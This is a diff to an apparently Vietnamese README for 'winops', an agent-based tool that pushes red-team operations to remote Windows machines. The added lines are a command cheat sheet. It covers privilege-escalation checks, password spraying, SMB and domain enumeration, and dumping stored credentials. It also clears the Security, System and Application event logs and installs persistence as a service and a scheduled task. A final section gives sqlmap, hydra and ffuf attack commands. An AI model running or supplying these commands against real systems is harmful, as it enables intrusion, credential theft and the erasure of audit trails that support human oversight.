@@ -96,3 +96,23 @@ winops send <TEN_MAY> redteam --op persistence --sub remove --name WinOpsPersist
 winops send <TEN_MAY> redteam --op registry --sub get --path "HKLM:\Software\Microsoft\Windows\CurrentVersion\Run" --name WinOpsPersist
 winops send <TEN_MAY> redteam --op arp
 ```
+
+### Bổ sung: ops redteam nâng cao
+
+```bash
+winops send <TEN_MAY> redteam --op privcheck                 # whoami /priv, SeImpersonate, AlwaysInstallElevated, unquoted service
+winops send <TEN_MAY> redteam --op spray --host 10.0.0.5 --users admin,user --passwords 123456,password --delay 300
+winops send <TEN_MAY> redteam --op smb_enum                  # net share / net session / net view
+winops send <TEN_MAY> redteam --op clean_logs                # wevtutil cl Security/System/Application
+winops send <TEN_MAY> redteam --op service_persist --sub add --name XSvc --value "C:\x.exe"
+winops send <TEN_MAY> redteam --op service_persist --sub remove --name XSvc
+winops send <TEN_MAY> redteam --op sched_persist --sub add --name XTask --command "cmd /c x.exe"
+winops send <TEN_MAY> redteam --op sched_persist --sub remove --name XTask
+winops send <TEN_MAY> redteam --op cmdkey                    # cmdkey /list (stored credentials)
+winops send <TEN_MAY> redteam --op ad_enum                   # domain / DC / users / groups
+```
+
+### SQLi / brute trên Linux (không qua agent)
+- SQLi: `sqlmap -u "<URL>" --batch --risk 2 --level 3 --dbs`
+- Brute: `hydra -L users.txt -P pass.txt <host> <service>` (ssh/ftp/smb/http-form…)
+- Web scan: `ffuf -u <URL>/FUZZ -w wordlist.txt`
